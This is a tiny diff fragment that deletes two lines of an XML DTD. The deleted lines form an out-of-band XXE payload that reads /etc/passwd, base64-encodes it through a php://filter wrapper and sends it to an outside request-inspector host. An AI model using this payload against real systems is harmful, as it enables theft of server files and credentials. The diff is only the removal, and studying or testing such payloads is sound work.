@@ -1,2 +1,0 @@
-<!ENTITY % data SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
-<!ENTITY % param1 "<!ENTITY exfil SYSTEM 'https://01maz45rmzrdw30g1n0e7bs5jx00-94bcabd12217af7dba3f.requestinspector.com/x?d=%data;'>">
